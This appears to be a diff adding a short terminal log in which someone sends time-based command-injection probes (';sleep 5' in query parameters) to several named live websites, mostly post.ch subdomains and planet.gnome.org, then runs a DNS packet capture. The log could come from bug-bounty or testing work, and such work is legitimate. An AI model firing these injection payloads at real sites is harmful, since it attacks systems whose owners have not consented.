@@ -1,0 +1,24 @@
+Here are the exact commands I typed in my terminal:
+
+# Check the first site
+curl -I https://practitioner.neu.dh-test.post.ch
+
+# Test with sleep (noticed the delay)
+time curl -s -o /dev/null "https://practitioner.neu.dh-test.post.ch?cmd=;sleep%205"
+
+# Test the second site
+time curl -s -o /dev/null "https://postbox-games.postdoc.post.ch?error=;sleep%205"
+
+# Third site
+time curl -s -o /dev/null "https://practitioner.sanela.dh-dev.post.ch?s=;sleep%205"
+
+# Fourth site
+time curl -s -o /dev/null "https://planet.gnome.org?action=;sleep%205"
+
+# Check my IP
+ip a
+
+# Capture DNS traffic
+sudo tcpdump -i eth1 -n host 10.0.2.15 and port 53
+
+-- that's everything I ran --
